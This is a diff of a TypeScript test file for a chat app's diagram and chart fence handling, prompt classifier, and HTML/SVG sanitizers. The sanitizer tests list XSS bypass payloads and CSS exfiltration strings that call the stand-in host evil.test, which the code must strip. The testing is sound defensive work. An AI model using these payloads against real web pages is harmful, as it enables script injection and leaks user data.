@@ -73,23 +73,27 @@ test("validates supported Mermaid diagram types and rejects malformed/truncated/
 test("normalizes compact single-line, 4-backtick, indented, and aliased visual fences", () => {
   const compactMermaid = '```mermaid flowchart LR; A["Read &amp; Parse"] --> B["Render"]```';
   const normalized = normalizeVisualFences(compactMermaid);
-  assert.match(normalized, /^```mermaid\nflowchart LR\nA\["Read &amp; Parse"\] --> B\["Render"\]\n```$/);
+  assert.match(
+    normalized,
+    /^```mermaid\nflowchart LR\nA\["Read &amp; Parse"\] --> B\["Render"\]\n```$/
+  );
 
-  const fourBackticks = '````mermaid:flowchart\nflowchart TD\n  A[Start] --> B[End]\n````';
+  const fourBackticks = "````mermaid:flowchart\nflowchart TD\n  A[Start] --> B[End]\n````";
   const normFour = normalizeVisualFences(fourBackticks);
   assert.match(normFour, /^```mermaid\nflowchart TD\n {2}A\[Start\] --> B\[End\]\n```$/);
 
-  const indented = '  ```mmd\n  sequenceDiagram\n    A->>B: ping\n  ```';
+  const indented = "  ```mmd\n  sequenceDiagram\n    A->>B: ping\n  ```";
   const normIndented = normalizeVisualFences(indented);
   assert.match(normIndented, /^```mermaid\n {2}sequenceDiagram\n {4}A->>B: ping\n```$/);
 
-  const compactJson = '```sara-ui:chart {"type":"chart","chartType":"bar","xAxisLabels":["A"],"series":[{"label":"S","values":[1]}]}```';
+  const compactJson =
+    '```sara-ui:chart {"type":"chart","chartType":"bar","xAxisLabels":["A"],"series":[{"label":"S","values":[1]}]}```';
   const normJson = normalizeVisualFences(compactJson);
   assert.match(normJson, /^```sara-ui:chart\n\{.*"chartType":"bar".*\}\n```$/);
 });
 
 test("extractFencedBlocks detects unclosed truncated visual fences", () => {
-  const unclosed = "Here is the chart:\n\n```sara-ui:chart\n{\"type\":\"chart\",\"chartType\":\"bar\"";
+  const unclosed = 'Here is the chart:\n\n```sara-ui:chart\n{"type":"chart","chartType":"bar"';
   const blocks = extractFencedBlocks(unclosed);
   assert.equal(blocks.length, 1);
   assert.equal(blocks[0]?.isClosed, false);
@@ -119,9 +123,7 @@ test("enforces semantic cross-reference rules in structured schemas", () => {
   const badGantt = GanttChartPayloadSchema.safeParse({
     type: "gantt",
     processes: [{ id: "P1", label: "P1", start: 0, end: 4, duration: 4 }],
-    table: [
-      { id: "P2", burstTime: 4, completionTime: 4, turnaroundTime: 4, waitingTime: 0 },
-    ],
+    table: [{ id: "P2", burstTime: 4, completionTime: 4, turnaroundTime: 4, waitingTime: 0 }],
   });
   assert.equal(badGantt.success, false);
 
@@ -229,7 +231,7 @@ test("[audit #7] normalizeVisualFences handles info-string metadata, header-on-f
   // 1. Info-string metadata after language (e.g. title="Auth Flow")
   const withInfoMeta = '````mermaid title="Auth Flow"\nflowchart TD\n  A[Start] --> B[End]\n````';
   const normInfo = normalizeVisualFences(withInfoMeta);
-  assert.equal(normInfo, '```mermaid\nflowchart TD\n  A[Start] --> B[End]\n```');
+  assert.equal(normInfo, "```mermaid\nflowchart TD\n  A[Start] --> B[End]\n```");
 
   // 2. Compact Mermaid with header on fence line and body on following lines
   const headerOnFenceLine = '```mermaid flowchart TD\n  A["Login"] --> B["Verify"]\n```';
@@ -253,7 +255,8 @@ test("[audit #7] normalizeVisualFences handles info-string metadata, header-on-f
   assert.match(extracted[0]?.body ?? "", /const x = 1;/);
 
   // 4. Indented Markdown code block (4 spaces) must NOT be corrupted
-  const indentedMarkdownCode = "Here is prose.\n\n    ```mermaid\n    not a real fence\n    ```\n\nMore prose.";
+  const indentedMarkdownCode =
+    "Here is prose.\n\n    ```mermaid\n    not a real fence\n    ```\n\nMore prose.";
   assert.equal(normalizeVisualFences(indentedMarkdownCode), indentedMarkdownCode);
 
   // 5. Idempotency + prose preservation
@@ -274,38 +277,48 @@ test("[audit #3] validateVisualResponse accepts all valid frontend-normalized al
     {
       name: "chart with data:[{name,value}]",
       request: "Plot a pie chart of market share",
-      fence: '```sara-ui:chart\n{"chartType":"pie","title":"Market Share","data":[{"name":"Brand A","value":65},{"name":"Brand B","value":35}]}\n```',
+      fence:
+        '```sara-ui:chart\n{"chartType":"pie","title":"Market Share","data":[{"name":"Brand A","value":65},{"name":"Brand B","value":35}]}\n```',
     },
     {
       name: "multi-series single-point pie",
       request: "Chart atmospheric gas composition",
-      fence: '```sara-ui:chart\n{"type":"chart","chartType":"pie","title":"Dry Air","xAxisLabels":["N2","O2"],"series":[{"label":"N2","values":[78]},{"label":"O2","values":[22]}]}\n```',
+      fence:
+        '```sara-ui:chart\n{"type":"chart","chartType":"pie","title":"Dry Air","xAxisLabels":["N2","O2"],"series":[{"label":"N2","values":[78]},{"label":"O2","values":[22]}]}\n```',
     },
     {
       name: "gantt with burst instead of duration",
       request: "Draw a gantt chart for FCFS scheduling",
-      fence: '```sara-ui:gantt\n{"title":"FCFS","processes":[{"id":"P1","burst":5},{"id":"P2","burst":3}]}\n```',
+      fence:
+        '```sara-ui:gantt\n{"title":"FCFS","processes":[{"id":"P1","burst":5},{"id":"P2","burst":3}]}\n```',
     },
     {
       name: "array with eliminate_left action",
       request: "Visualize binary search array",
-      fence: '```sara-ui:array\n{"type":"array","array":[2,5,8,12],"target":8,"steps":[{"step":1,"low":0,"high":3,"mid":1,"action":"eliminate_left","explanation":"discard left"}]}\n```',
+      fence:
+        '```sara-ui:array\n{"type":"array","array":[2,5,8,12],"target":8,"steps":[{"step":1,"low":0,"high":3,"mid":1,"action":"eliminate_left","explanation":"discard left"}]}\n```',
     },
     {
       name: "lifecycle with dictionary states",
       request: "Draw a process lifecycle diagram",
-      fence: '```sara-ui:lifecycle\n{"title":"OS Lifecycle","states":{"new":{"title":"New","description":"Created"},"ready":{"title":"Ready","description":"Waiting"}}}\n```',
+      fence:
+        '```sara-ui:lifecycle\n{"title":"OS Lifecycle","states":{"new":{"title":"New","description":"Created"},"ready":{"title":"Ready","description":"Waiting"}}}\n```',
     },
     {
       name: "provider-wrapped visualization envelope on non-composite chart",
       request: "Show a bar chart of scores",
-      fence: '```sara-ui:chart\n{"visualization":{"type":"chart","chartType":"bar","title":"Scores","xAxisLabels":["A","B"],"series":[{"label":"Score","values":[10,20]}]}}\n```',
+      fence:
+        '```sara-ui:chart\n{"visualization":{"type":"chart","chartType":"bar","title":"Scores","xAxisLabels":["A","B"],"series":[{"label":"Score","values":[10,20]}]}}\n```',
     },
   ];
 
   for (const tc of cases) {
     const res = validateVisualResponse(tc.request, tc.fence);
-    assert.equal(res.status, "valid", `${tc.name} should validate without repair, got issues: ${res.issues.join("; ")}`);
+    assert.equal(
+      res.status,
+      "valid",
+      `${tc.name} should validate without repair, got issues: ${res.issues.join("; ")}`
+    );
   }
 });
 
@@ -313,11 +326,21 @@ test("[audit #2] HTML and SVG sanitizers neutralize full XSS bypass corpus using
   const htmlBypasses: Array<{ name: string; input: string }> = [
     { name: "unclosed script", input: "<div>Hello</div><script>alert(1)" },
     { name: "nested script", input: "<scr<script>ipt>alert(1)</scr</script>ipt><p>Safe</p>" },
-    { name: "entity-encoded javascript href", input: '<a href="&#106;avascript:alert(1)">Click</a>' },
-    { name: "style breakout script", input: "<style>p{color:red}</style><script>alert(1)</script><p>OK</p>" },
+    {
+      name: "entity-encoded javascript href",
+      input: '<a href="&#106;avascript:alert(1)">Click</a>',
+    },
+    {
+      name: "style breakout script",
+      input: "<style>p{color:red}</style><script>alert(1)</script><p>OK</p>",
+    },
     { name: "mixed case onerror", input: '<ImG sRc="x" OnErRoR="alert(1)" />' },
     { name: "null byte in script", input: "<scr\u0000ipt>alert(1)</script><p>Clean</p>" },
-    { name: "iframe embed object form meta link base", input: '<iframe src="https://evil.test"></iframe><object data="x"></object><embed src="x"><form action="https://evil.test"></form><meta http-equiv="refresh" content="0;url=https://evil.test"><link rel="stylesheet" href="https://evil.test"><base href="https://evil.test"><p>Safe</p>' },
+    {
+      name: "iframe embed object form meta link base",
+      input:
+        '<iframe src="https://evil.test"></iframe><object data="x"></object><embed src="x"><form action="https://evil.test"></form><meta http-equiv="refresh" content="0;url=https://evil.test"><link rel="stylesheet" href="https://evil.test"><base href="https://evil.test"><p>Safe</p>',
+    },
   ];
 
   for (const tc of htmlBypasses) {
@@ -325,17 +348,46 @@ test("[audit #2] HTML and SVG sanitizers neutralize full XSS bypass corpus using
     assert.doesNotMatch(out, /<\s*script\b/i, `${tc.name}: script tag survived -> ${out}`);
     assert.doesNotMatch(out, /\bon[a-z]+\s*=/i, `${tc.name}: event handler survived -> ${out}`);
     assert.doesNotMatch(out, /javascript\s*:/i, `${tc.name}: javascript URL survived -> ${out}`);
-    assert.doesNotMatch(out, /&#106;avascript/i, `${tc.name}: entity-encoded javascript URL survived -> ${out}`);
-    assert.doesNotMatch(out, /<\s*(?:iframe|object|embed|form|meta|link|base)\b/i, `${tc.name}: forbidden tag survived -> ${out}`);
+    assert.doesNotMatch(
+      out,
+      /&#106;avascript/i,
+      `${tc.name}: entity-encoded javascript URL survived -> ${out}`
+    );
+    assert.doesNotMatch(
+      out,
+      /<\s*(?:iframe|object|embed|form|meta|link|base)\b/i,
+      `${tc.name}: forbidden tag survived -> ${out}`
+    );
   }
 
   const svgBypasses: Array<{ name: string; input: string }> = [
-    { name: "animate targeting href", input: '<svg viewBox="0 0 10 10"><a href="#ok"><animate attributeName="href" to="javascript:alert(1)" /><rect width="10" height="10"/></a></svg>' },
-    { name: "set targeting xlink:href", input: '<svg viewBox="0 0 10 10"><a href="#ok"><set attributeName="xlink:href" to="javascript:alert(1)" /><rect width="10" height="10"/></a></svg>' },
-    { name: "use with data:image/svg+xml", input: '<svg viewBox="0 0 10 10"><use href="data:image/svg+xml;base64,PHN2Zz4=" /></svg>' },
-    { name: "use with external https href", input: '<svg viewBox="0 0 10 10"><use xlink:href="https://evil.test/x.svg#id" /></svg>' },
-    { name: "foreignObject script", input: '<svg viewBox="0 0 10 10"><foreignObject><div onload="alert(1)"><script>alert(1)</script></div></foreignObject><text x="1" y="5">Visible</text></svg>' },
-    { name: "onload mixed case", input: '<svg viewBox="0 0 10 10" OnLoAd="alert(1)"><text x="1" y="5">Visible</text></svg>' },
+    {
+      name: "animate targeting href",
+      input:
+        '<svg viewBox="0 0 10 10"><a href="#ok"><animate attributeName="href" to="javascript:alert(1)" /><rect width="10" height="10"/></a></svg>',
+    },
+    {
+      name: "set targeting xlink:href",
+      input:
+        '<svg viewBox="0 0 10 10"><a href="#ok"><set attributeName="xlink:href" to="javascript:alert(1)" /><rect width="10" height="10"/></a></svg>',
+    },
+    {
+      name: "use with data:image/svg+xml",
+      input: '<svg viewBox="0 0 10 10"><use href="data:image/svg+xml;base64,PHN2Zz4=" /></svg>',
+    },
+    {
+      name: "use with external https href",
+      input: '<svg viewBox="0 0 10 10"><use xlink:href="https://evil.test/x.svg#id" /></svg>',
+    },
+    {
+      name: "foreignObject script",
+      input:
+        '<svg viewBox="0 0 10 10"><foreignObject><div onload="alert(1)"><script>alert(1)</script></div></foreignObject><text x="1" y="5">Visible</text></svg>',
+    },
+    {
+      name: "onload mixed case",
+      input: '<svg viewBox="0 0 10 10" OnLoAd="alert(1)"><text x="1" y="5">Visible</text></svg>',
+    },
   ];
 
   for (const tc of svgBypasses) {
@@ -343,27 +395,43 @@ test("[audit #2] HTML and SVG sanitizers neutralize full XSS bypass corpus using
     assert.doesNotMatch(out, /<\s*script\b/i, `${tc.name}: script survived -> ${out}`);
     assert.doesNotMatch(out, /\bon[a-z]+\s*=/i, `${tc.name}: event handler survived -> ${out}`);
     assert.doesNotMatch(out, /javascript\s*:/i, `${tc.name}: javascript URL survived -> ${out}`);
-    assert.doesNotMatch(out, /<\s*(?:foreignObject|animate|set)\b/i, `${tc.name}: forbidden SVG tag survived -> ${out}`);
-    assert.doesNotMatch(out, /data:image\/svg\+xml|https:\/\/evil\.test/i, `${tc.name}: unsafe SVG href survived -> ${out}`);
+    assert.doesNotMatch(
+      out,
+      /<\s*(?:foreignObject|animate|set)\b/i,
+      `${tc.name}: forbidden SVG tag survived -> ${out}`
+    );
+    assert.doesNotMatch(
+      out,
+      /data:image\/svg\+xml|https:\/\/evil\.test/i,
+      `${tc.name}: unsafe SVG href survived -> ${out}`
+    );
   }
 
   // Internal fragment #id on <use> MUST still work for valid SVG
-  const validSvg = '<svg viewBox="0 0 20 20"><defs><circle id="dot" r="5"/></defs><use href="#dot"/><text x="2" y="10">Safe</text></svg>';
+  const validSvg =
+    '<svg viewBox="0 0 20 20"><defs><circle id="dot" r="5"/></defs><use href="#dot"/><text x="2" y="10">Safe</text></svg>';
   const cleanValid = sanitizeSvgMarkup(validSvg);
   assert.match(cleanValid, /#dot/);
   assert.match(cleanValid, /Safe/);
 
   // Exported HTML and SVG must be sanitized and HTML must include restrictive CSP
-  const exportedHtml = prepareArtifactExportContent('<p>Hi</p><script>alert(1)</script>', 'html');
+  const exportedHtml = prepareArtifactExportContent("<p>Hi</p><script>alert(1)</script>", "html");
   assert.doesNotMatch(exportedHtml, /<script/i);
-  assert.match(exportedHtml, /Content-Security-Policy/);  assert.match(exportedHtml, /script-src 'none'/);
-  const exportedSvg = prepareArtifactExportContent('<svg onload="alert(1)"><text>OK</text></svg>', 'svg');
+  assert.match(exportedHtml, /Content-Security-Policy/);
+  assert.match(exportedHtml, /script-src 'none'/);
+  const exportedSvg = prepareArtifactExportContent(
+    '<svg onload="alert(1)"><text>OK</text></svg>',
+    "svg"
+  );
   assert.doesNotMatch(exportedSvg, /onload=/i);
   assert.match(exportedSvg, /OK/);
 });
 
 test("[audit #6] classifyVisualRequest achieves high precision and recall across >=40 positive and >=40 negative prompts", () => {
-  const positives: Array<{ prompt: string; expected: "diagram" | "chart" | "presentation" | "visual" }> = [
+  const positives: Array<{
+    prompt: string;
+    expected: "diagram" | "chart" | "presentation" | "visual";
+  }> = [
     { prompt: "Draw a flowchart of OAuth2 authorization code flow", expected: "diagram" },
     { prompt: "Create a sequence diagram for TLS 1.3 handshake", expected: "diagram" },
     { prompt: "Show me a state diagram of an OS process lifecycle", expected: "diagram" },
@@ -381,7 +449,10 @@ test("[audit #6] classifyVisualRequest achieves high precision and recall across
     { prompt: "Map out the CI/CD workflow in a flowchart", expected: "diagram" },
     { prompt: "Plot a bar chart comparing Q1-Q4 revenue: 10, 20, 30, 40", expected: "chart" },
     { prompt: "Create a line chart of monthly active users", expected: "chart" },
-    { prompt: "Show a pie chart of dry air composition (78% N2, 21% O2, 1% Ar)", expected: "chart" },
+    {
+      prompt: "Show a pie chart of dry air composition (78% N2, 21% O2, 1% Ar)",
+      expected: "chart",
+    },
     { prompt: "Generate a doughnut chart for browser market share", expected: "chart" },
     { prompt: "Make an area chart of memory usage over time", expected: "chart" },
     { prompt: "Graph y = x^2 from -5 to 5", expected: "chart" },
@@ -470,8 +541,16 @@ test("[audit #6] classifyVisualRequest achieves high precision and recall across
     }
   }
 
-  assert.equal(falsePositives.length, 0, `False positives (${falsePositives.length}):\n${falsePositives.join("\n")}`);
-  assert.equal(falseNegatives.length, 0, `False negatives (${falseNegatives.length}):\n${falseNegatives.join("\n")}`);
+  assert.equal(
+    falsePositives.length,
+    0,
+    `False positives (${falsePositives.length}):\n${falsePositives.join("\n")}`
+  );
+  assert.equal(
+    falseNegatives.length,
+    0,
+    `False negatives (${falseNegatives.length}):\n${falseNegatives.join("\n")}`
+  );
 });
 
 test("[audit #11] ChartVisualPayloadSchema rejects all-zero pie and doughnut charts", () => {
@@ -491,7 +570,11 @@ test("[audit #11] ChartVisualPayloadSchema rejects all-zero pie and doughnut cha
     xAxisLabels: ["A", "B"],
     series: [{ label: "Share", values: [0, 0] }],
   });
-  assert.equal(zeroDoughnut.success, false, "All-zero doughnut chart must be rejected at contract level");
+  assert.equal(
+    zeroDoughnut.success,
+    false,
+    "All-zero doughnut chart must be rejected at contract level"
+  );
 });
 
 test("[audit #12] ProcessLifecyclePayloadSchema rejects transitions referencing undeclared targetStateId", () => {
@@ -508,7 +591,11 @@ test("[audit #12] ProcessLifecyclePayloadSchema rejects transitions referencing 
       },
     ],
   });
-  assert.equal(badTransition.success, false, "Transition to undeclared targetStateId must be rejected");
+  assert.equal(
+    badTransition.success,
+    false,
+    "Transition to undeclared targetStateId must be rejected"
+  );
 });
 
 test("[audit #2] SVG and HTML sanitizers block CSS url() exfiltration, @import, expression(), and escaped CSS bypasses", () => {
@@ -516,43 +603,54 @@ test("[audit #2] SVG and HTML sanitizers block CSS url() exfiltration, @import, 
     {
       name: "SVG <style> url() exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>.node { background-image: url("https://evil.test/exfil?x=1"); fill: #1e293b; }</style><rect class="node" width="50" height="50"/><text x="10" y="20">OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>.node { background-image: url("https://evil.test/exfil?x=1"); fill: #1e293b; }</style><rect class="node" width="50" height="50"/><text x="10" y="20">OK</text></svg>',
     },
     {
       name: "SVG <style> @import exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>@import url("https://evil.test/steal.css"); .a { fill: red; }</style><text x="10" y="20">OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>@import url("https://evil.test/steal.css"); .a { fill: red; }</style><text x="10" y="20">OK</text></svg>',
     },
     {
       name: "SVG <style> @import bare string",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>@import "https://evil.test/steal.css"; text { fill: #000; }</style><text x="10" y="20">OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>@import "https://evil.test/steal.css"; text { fill: #000; }</style><text x="10" y="20">OK</text></svg>',
     },
     {
       name: "SVG <style> CSS hex-escaped url()",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>rect { background: \\75\\72\\6c(https://evil.test/leak); }</style><text x="10" y="20">OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>rect { background: \\75\\72\\6c(https://evil.test/leak); }</style><text x="10" y="20">OK</text></svg>',
     },
     {
       name: "SVG <style> expression() and behavior",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>rect { width: expression(alert(1)); behavior: url(evil.htc); }</style><text x="10" y="20">OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>rect { width: expression(alert(1)); behavior: url(evil.htc); }</style><text x="10" y="20">OK</text></svg>',
     },
     {
       name: "SVG inline style attribute url() exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><rect style="background: url(https://evil.test/p.png); fill: #1e293b;" width="50" height="50"/><text x="10" y="20">OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><rect style="background: url(https://evil.test/p.png); fill: #1e293b;" width="50" height="50"/><text x="10" y="20">OK</text></svg>',
     },
     {
       name: "HTML inline style attribute url() exfiltration",
       mode: "html",
-      input: '<div style="background-image: url(https://evil.test/track.gif); color: black;">Safe</div>',
+      input:
+        '<div style="background-image: url(https://evil.test/track.gif); color: black;">Safe</div>',
     },
   ];
 
   for (const tc of cssExfilCases) {
     const out = tc.mode === "svg" ? sanitizeSvgMarkup(tc.input) : sanitizeHtmlForPreview(tc.input);
-    assert.doesNotMatch(out, /https:\/\/evil\.test/i, `${tc.name}: external URL survived -> ${out}`);
+    assert.doesNotMatch(
+      out,
+      /https:\/\/evil\.test/i,
+      `${tc.name}: external URL survived -> ${out}`
+    );
     assert.doesNotMatch(out, /@import/i, `${tc.name}: @import survived -> ${out}`);
     assert.doesNotMatch(out, /\bexpression\s*\(/i, `${tc.name}: expression() survived -> ${out}`);
     assert.doesNotMatch(out, /\bbehavior\s*:/i, `${tc.name}: behavior: survived -> ${out}`);
@@ -568,13 +666,19 @@ test("[audit #2] SVG and HTML sanitizers block CSS url() exfiltration, @import, 
 });
 
 test("[audit #6] held-out >=60-prompt evaluation (terse, colloquial, and adversarial prompts)", () => {
-  const heldOutPositives: Array<{ prompt: string; expected: "diagram" | "chart" | "presentation" | "visual" }> = [
+  const heldOutPositives: Array<{
+    prompt: string;
+    expected: "diagram" | "chart" | "presentation" | "visual";
+  }> = [
     { prompt: "sequence diagram for login", expected: "diagram" },
     { prompt: "flowchart: signup -> verify -> done", expected: "diagram" },
     { prompt: "gantt for a 6-week launch", expected: "diagram" },
     { prompt: "compare SQL vs NoSQL in a table", expected: "visual" },
     { prompt: "bar chart: Q1 10, Q2 20, Q3 35", expected: "chart" },
-    { prompt: "pie chart of browser share (Chrome 65%, Safari 18%, Firefox 17%)", expected: "chart" },
+    {
+      prompt: "pie chart of browser share (Chrome 65%, Safari 18%, Firefox 17%)",
+      expected: "chart",
+    },
     { prompt: "ER diagram: users, orders, items", expected: "diagram" },
     { prompt: "state diagram of an e-commerce order", expected: "diagram" },
     { prompt: "class diagram for a bank account", expected: "diagram" },
@@ -678,41 +782,52 @@ test("[audit #6] held-out >=60-prompt evaluation (terse, colloquial, and adversa
 });
 
 test("[audit #2] CSS allowlist drops image-set, -webkit-image-set, cursor:url(), @font-face, @namespace, element(), attr(), comment-split tokens, and unicode escapes", () => {
-  const allowlistBypasses: Array<{ name: string; input: string; mode: "svg" | "html"; forbidden: RegExp }> = [
+  const allowlistBypasses: Array<{
+    name: string;
+    input: string;
+    mode: "svg" | "html";
+    forbidden: RegExp;
+  }> = [
     {
       name: "image-set() exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>rect { background-image: image-set("https://evil.test/a.png" 1x); }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>rect { background-image: image-set("https://evil.test/a.png" 1x); }</style><text>OK</text></svg>',
       forbidden: /image-set|evil\.test/i,
     },
     {
       name: "-webkit-image-set() exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>rect { background: -webkit-image-set("https://evil.test/b.png" 1x); }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>rect { background: -webkit-image-set("https://evil.test/b.png" 1x); }</style><text>OK</text></svg>',
       forbidden: /-webkit-image-set|evil\.test/i,
     },
     {
       name: "cursor: url() exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>svg { cursor: url(https://evil.test/c.cur), auto; }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>svg { cursor: url(https://evil.test/c.cur), auto; }</style><text>OK</text></svg>',
       forbidden: /cursor|evil\.test/i,
     },
     {
       name: "@font-face exfiltration",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>@font-face { font-family: leak; src: url("https://evil.test/f.woff2"); } text { font-family: leak; }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>@font-face { font-family: leak; src: url("https://evil.test/f.woff2"); } text { font-family: leak; }</style><text>OK</text></svg>',
       forbidden: /@font-face|evil\.test/i,
     },
     {
       name: "@namespace rule",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>@namespace url(http://www.w3.org/1999/xhtml); text { fill: #0f172a; }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>@namespace url(http://www.w3.org/1999/xhtml); text { fill: #0f172a; }</style><text>OK</text></svg>',
       forbidden: /@namespace/i,
     },
     {
       name: "element() CSS function",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>rect { background: element(#secret); }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>rect { background: element(#secret); }</style><text>OK</text></svg>',
       forbidden: /element\(/i,
     },
     {
@@ -724,25 +839,29 @@ test("[audit #2] CSS allowlist drops image-set, -webkit-image-set, cursor:url(),
     {
       name: "CSS comment splitting url() token",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>rect { background: u/**/rl(https://evil.test/split.png); fill: #1e293b; }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>rect { background: u/**/rl(https://evil.test/split.png); fill: #1e293b; }</style><text>OK</text></svg>',
       forbidden: /evil\.test|u\/\*|\burl\(/i,
     },
     {
       name: "CSS comment splitting @import token",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>@im/**/port "https://evil.test/s.css"; text { fill: #0f172a; }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>@im/**/port "https://evil.test/s.css"; text { fill: #0f172a; }</style><text>OK</text></svg>',
       forbidden: /evil\.test|import/i,
     },
     {
       name: "CSS unicode escape for @import and url()",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>\\000040import "https://evil.test/u.css"; rect { background: \\75\\72\\6c(https://evil.test/u.png); }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>\\000040import "https://evil.test/u.css"; rect { background: \\75\\72\\6c(https://evil.test/u.png); }</style><text>OK</text></svg>',
       forbidden: /evil\.test|import/i,
     },
     {
       name: "non-allowlisted property dropped",
       mode: "svg",
-      input: '<svg viewBox="0 0 100 100"><style>text { content: "hijack"; fill: #0f172a; }</style><text>OK</text></svg>',
+      input:
+        '<svg viewBox="0 0 100 100"><style>text { content: "hijack"; fill: #0f172a; }</style><text>OK</text></svg>',
       forbidden: /content\s*:/i,
     },
   ];
@@ -836,13 +955,18 @@ test("regression: SVG CSS scoping, multi-line Mermaid init, negated visual reque
           title: "Supplier delay",
           risk: { title: "Late shipment", basis: "Port congestion", likelihood: "medium" },
           baseline: { finish_date: "2026-06-30" },
-          scenarios: [{ id: "delay-14", title: "14-day delay", delay_calendar_days: 14, budget_delta: 2000 }],
+          scenarios: [
+            { id: "delay-14", title: "14-day delay", delay_calendar_days: 14, budget_delta: 2000 },
+          ],
         },
       ],
     }),
     "```",
   ].join("\n");
-  assert.equal(validateVisualResponse("Compare risk scenario", snakeCaseRiskScenario).status, "valid");
+  assert.equal(
+    validateVisualResponse("Compare risk scenario", snakeCaseRiskScenario).status,
+    "valid"
+  );
 });
 
 test("Mermaid fence aliases, diagram headers, tilde fences, and untagged fences normalize and classify accurately", () => {
@@ -851,7 +975,10 @@ test("Mermaid fence aliases, diagram headers, tilde fences, and untagged fences 
     const fenced = `\`\`\`${lang}\nsequenceDiagram\n  Alice->>Bob: Hello\n\`\`\``;
     const norm = normalizeVisualFences(fenced);
     assert.equal(norm, "```mermaid\nsequenceDiagram\n  Alice->>Bob: Hello\n```");
-    assert.equal(classifyVisualFence(lang, "sequenceDiagram\n  Alice->>Bob: Hello").kind, "mermaid");
+    assert.equal(
+      classifyVisualFence(lang, "sequenceDiagram\n  Alice->>Bob: Hello").kind,
+      "mermaid"
+    );
   }
 
   // Header-as-fence-language without header in body -> prepends header
@@ -867,14 +994,26 @@ test("Mermaid fence aliases, diagram headers, tilde fences, and untagged fences 
     { fenceLang: "mindmap", body: "  root((Core))\n    Leaf", expectedHeader: "mindmap" },
     { fenceLang: "timeline", body: "  2024 : Launch\n  2025 : Scale", expectedHeader: "timeline" },
     { fenceLang: "gitGraph", body: "  commit\n  branch main", expectedHeader: "gitGraph" },
-    { fenceLang: "quadrantChart", body: "  title Matrix\n  x-axis Low --> High", expectedHeader: "quadrantChart" },
-    { fenceLang: "journey", body: "  title Day\n  section AM\n    Coffee: 5: Me", expectedHeader: "journey" },
+    {
+      fenceLang: "quadrantChart",
+      body: "  title Matrix\n  x-axis Low --> High",
+      expectedHeader: "quadrantChart",
+    },
+    {
+      fenceLang: "journey",
+      body: "  title Day\n  section AM\n    Coffee: 5: Me",
+      expectedHeader: "journey",
+    },
   ];
 
   for (const tc of headerAliases) {
     const fenced = `\`\`\`${tc.fenceLang}\n${tc.body}\n\`\`\``;
     const norm = normalizeVisualFences(fenced);
-    assert.equal(norm, `\`\`\`mermaid\n${tc.expectedHeader}\n${tc.body}\n\`\`\``, `normalize failed for ${tc.fenceLang}`);
+    assert.equal(
+      norm,
+      `\`\`\`mermaid\n${tc.expectedHeader}\n${tc.body}\n\`\`\``,
+      `normalize failed for ${tc.fenceLang}`
+    );
     assert.equal(normalizeVisualFences(norm), norm, `idempotency failed for ${tc.fenceLang}`);
 
     const directClassified = classifyVisualFence(tc.fenceLang, tc.body, true);
@@ -894,15 +1033,25 @@ test("Mermaid fence aliases, diagram headers, tilde fences, and untagged fences 
   assert.equal(compactHeader, "```mermaid\nflowchart LR\nA[In] --> B[Out]\n```");
 
   // diagram / sara-ui:diagram / sara-ui:flowchart / json:diagram / json:flowchart with Mermaid vs JSON
-  for (const lang of ["diagram", "sara-ui:diagram", "sara-ui:flowchart", "json:diagram", "json:flowchart"]) {
-    const mermaidBody = '%%{init: {"theme": "base"}}%%\n%% leading comment\nflowchart LR\n  A --> B';
+  for (const lang of [
+    "diagram",
+    "sara-ui:diagram",
+    "sara-ui:flowchart",
+    "json:diagram",
+    "json:flowchart",
+  ]) {
+    const mermaidBody =
+      '%%{init: {"theme": "base"}}%%\n%% leading comment\nflowchart LR\n  A --> B';
     const norm = normalizeVisualFences(`\`\`\`${lang}\n${mermaidBody}\n\`\`\``);
     assert.equal(norm, `\`\`\`mermaid\n${mermaidBody}\n\`\`\``);
     assert.equal(classifyVisualFence(lang, mermaidBody).kind, "mermaid");
   }
 
   const jsonDiagramBody = JSON.stringify({
-    nodes: [{ id: "a", label: "Client" }, { id: "b", label: "Server" }],
+    nodes: [
+      { id: "a", label: "Client" },
+      { id: "b", label: "Server" },
+    ],
     edges: [{ source: "a", target: "b", text: "HTTP" }],
   });
   assert.equal(classifyVisualFence("sara-ui:diagram", jsonDiagramBody).kind, "intelligent-ui");
@@ -910,13 +1059,20 @@ test("Mermaid fence aliases, diagram headers, tilde fences, and untagged fences 
 
   // Untagged Mermaid vs plain prose starting with "Graph"
   const untaggedMermaid = "```\nflowchart LR\n  A[Client] --> B[Server]\n```";
